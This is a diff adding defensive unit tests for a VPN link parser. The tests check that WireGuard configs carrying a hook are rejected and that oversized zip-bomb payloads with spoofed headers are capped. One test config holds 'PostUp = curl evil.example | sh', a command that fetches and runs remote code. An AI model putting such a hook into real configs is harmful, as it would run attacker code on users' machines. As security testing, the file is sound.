@@ -102,6 +102,35 @@ describe('vpnConfFromLink', () => {
     expect(conf).toContain('Endpoint = 1.2.3.4:51820');
     expect(conf).not.toMatch(/\uFFFD/);
   });
+
+  it('rejects plain and qCompress vpn:// links carrying wg-quick hooks', async () => {
+    const hooked = sampleConf.replace('Jc = 4', 'Jc = 4\nPostUp = curl evil.example | sh');
+    const plainLink = vpnUriFromBytes(new TextEncoder().encode(hooked));
+    await expect(vpnConfFromLink(plainLink)).resolves.toBe('');
+
+    const env = {
+      defaultContainer: 'amnezia-awg',
+      containers: [
+        {
+          container: 'amnezia-awg',
+          awg: { last_config: JSON.stringify({ config: hooked }) },
+        },
+      ],
+    };
+    const qLink = vpnUriFromBytes(qCompress(new TextEncoder().encode(JSON.stringify(env))));
+    await expect(vpnConfFromLink(qLink)).resolves.toBe('');
+  });
+
+  it('rejects zlib zip bombs exceeding the 1 MiB payload cap even with spoofed header length', async () => {
+    const bombPayload = new Uint8Array(1_200_000).fill(0x41);
+    const z = deflateSync(bombPayload);
+    const spoofed = new Uint8Array(4 + z.length);
+    // Spoof the 4-byte qCompress header as small (100 bytes) to test streaming cap.
+    new DataView(spoofed.buffer).setUint32(0, 100, false);
+    spoofed.set(z, 4);
+    const link = vpnUriFromBytes(spoofed);
+    await expect(vpnConfFromLink(link)).resolves.toBe('');
+  });
 });
 
 describe('vpnUriFromConf (panel-side envelope encoder)', () => {
